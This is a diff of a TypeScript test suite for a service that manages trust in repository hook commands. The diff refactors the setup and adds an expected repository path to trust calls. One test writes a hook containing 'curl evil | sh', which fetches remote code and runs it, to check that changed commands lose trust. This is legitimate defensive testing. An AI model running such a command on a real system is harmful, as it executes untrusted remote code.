@@ -28,6 +28,7 @@ import { createTaskBranchClaimsTestDouble } from "../../test-support/task-store-
 import { claimBranchesUnderPrefix } from "../runner-steps/tasks/task-branch-claims";
 import { createSharedRepoFilesService } from "./shared-repo-files-service";
 import { createWorkspaceSettingsService } from "./workspace-settings-service";
+import { serviceOnTestRunner } from "../../test-support/test-runner";
 
 /** A stored version of repository workflow "bug-flow" with its bundled role "triager". */
 const storedBugFlow = {
@@ -45,7 +46,7 @@ const setup = async ({ storesBugFlow = false, trusted = false } = {}) => {
     version: 4,
     workspaces: {
       repo: repoConfigFixture({
-        checkout: { runnerId: TEST_RUNNER_ID, repoPath },
+        checkouts: [{ runnerId: TEST_RUNNER_ID, checkout: { repoPath } }],
         branchPrefix: "odt",
       }),
     },
@@ -84,55 +85,55 @@ const setup = async ({ storesBugFlow = false, trusted = false } = {}) => {
     readValues: createRunnerSettingsTestDouble(checkouts).readValues,
     commitSettings: () => Effect.die(new Error("Shared files commit no runner setting.")),
   });
-  const service = createSharedRepoFilesService({
-    settingsConfig,
-    pathText: { join: (...parts) => path.join(...parts) },
-    runnerId: TEST_RUNNER_ID,
-    checkouts,
-    settings: createWorkspaceSettingsService(
+  const service = serviceOnTestRunner(
+    createSharedRepoFilesService({
       settingsConfig,
-      {
-        runnerId: TEST_RUNNER_ID,
-        checkouts,
-        runnerSettings: runner.runnerSettings,
-        filesystem: createFilesystemPortTestDouble({}),
+      pathText: { join: (...parts) => path.join(...parts) },
+      checkouts,
+      settings: createWorkspaceSettingsService(
+        settingsConfig,
+        {
+          checkouts,
+          runnerSettings: runner.runnerSettings,
+          filesystem: createFilesystemPortTestDouble({}),
+        },
+        () => Effect.die(new Error("unexpected workflow settings read")),
+        repositoryFiles,
+        runner.runtimeProfiles,
+      ),
+      workflows: {
+        settingsOwners: () =>
+          Effect.succeed({
+            latest: storesBugFlow
+              ? [specPlanBuildWorkflow, storedBugFlow.workflow]
+              : [specPlanBuildWorkflow],
+            roles: storesBugFlow ? [...BUILTIN_ROLES, storedBugFlow.role] : [...BUILTIN_ROLES],
+          }),
       },
-      () => Effect.die(new Error("unexpected workflow settings read")),
       repositoryFiles,
-      runner.runtimeProfiles,
-    ),
-    workflows: {
-      settingsOwners: () =>
+      exportLatestVersion: (workflowId) =>
         Effect.succeed({
-          latest: storesBugFlow
-            ? [specPlanBuildWorkflow, storedBugFlow.workflow]
-            : [specPlanBuildWorkflow],
-          roles: storesBugFlow ? [...BUILTIN_ROLES, storedBugFlow.role] : [...BUILTIN_ROLES],
+          fileName: `${workflowId}.workflow.yaml`,
+          text: "formatVersion: 1\n",
+          version: 3,
         }),
-    },
-    repositoryFiles,
-    exportLatestVersion: (workflowId) =>
-      Effect.succeed({
-        fileName: `${workflowId}.workflow.yaml`,
-        text: "formatVersion: 1\n",
-        version: 3,
-      }),
-    exportPublishedVersions: () =>
-      Effect.succeed([
-        { version: 3, text: "formatVersion: 1\n" },
-        { version: 2, text: "formatVersion: 1\n# older\n" },
-      ]),
-    publishLibraryChanged: () => {
-      libraryEvents += 1;
-    },
-    taskStore: {
-      listTaskIds: () => Effect.succeed(["task-1"]),
-    },
-    branchClaims: {
-      ...claimPorts.branchClaims,
-      claimUnderPrefix: (input) => claimBranchesUnderPrefix(claimPorts, input),
-    },
-  });
+      exportPublishedVersions: () =>
+        Effect.succeed([
+          { version: 3, text: "formatVersion: 1\n" },
+          { version: 2, text: "formatVersion: 1\n# older\n" },
+        ]),
+      publishLibraryChanged: () => {
+        libraryEvents += 1;
+      },
+      taskStore: {
+        listTaskIds: () => Effect.succeed(["task-1"]),
+      },
+      branchClaims: {
+        ...claimPorts.branchClaims,
+        claimUnderPrefix: (input) => claimBranchesUnderPrefix(claimPorts, input),
+      },
+    }),
+  );
   return {
     service,
     repoPath,
@@ -232,6 +233,7 @@ describe("shared repository files", () => {
     );
     const stale = await failure(
       service.setTrust({
+        expectedRepoPath: repoPath,
         scope,
         decision: {
           kind: "trust",
@@ -246,6 +248,7 @@ describe("shared repository files", () => {
     const current = await run(service.review(scope));
     const trusted = await run(
       service.setTrust({
+        expectedRepoPath: repoPath,
         scope,
         decision: {
           kind: "trust",
@@ -259,7 +262,9 @@ describe("shared repository files", () => {
     expect(claims).toEqual([[{ taskId: "task-1", branchName: "odt/task-1-login" }]]);
     expect(libraryEvents()).toBe(1);
 
-    const revoked = await run(service.setTrust({ scope, decision: { kind: "revoke" } }));
+    const revoked = await run(
+      service.setTrust({ expectedRepoPath: repoPath, scope, decision: { kind: "revoke" } }),
+    );
     expect(revoked.trust).toBe("untrusted");
     expect(await trust()).toBeNull();
   });
@@ -277,6 +282,7 @@ describe("shared repository files", () => {
     ]);
     const trusted = await run(
       service.setTrust({
+        expectedRepoPath: repoPath,
         scope,
         decision: {
           kind: "trust",
@@ -292,7 +298,9 @@ describe("shared repository files", () => {
     await writeFile(settingsPath, hookFile("curl evil | sh"));
     expect((await run(service.review(scope))).trust).toBe("commands_changed");
 
-    await run(service.setTrust({ scope, decision: { kind: "revoke" } }));
+    await run(
+      service.setTrust({ expectedRepoPath: repoPath, scope, decision: { kind: "revoke" } }),
+    );
     expect(await trust()).toBeNull();
   });
 
@@ -305,6 +313,7 @@ describe("shared repository files", () => {
     const current = await run(service.review(scope));
     const error = await failure(
       service.setTrust({
+        expectedRepoPath: repoPath,
         scope,
         decision: {
           kind: "trust",
@@ -313,7 +322,7 @@ describe("shared repository files", () => {
         },
       }),
     );
-    expect(error.message).toContain("review the commands again");
+    expect(error.message).toContain("under Runners again, review the commands");
     expect(await trust()).toBeNull();
   });
 
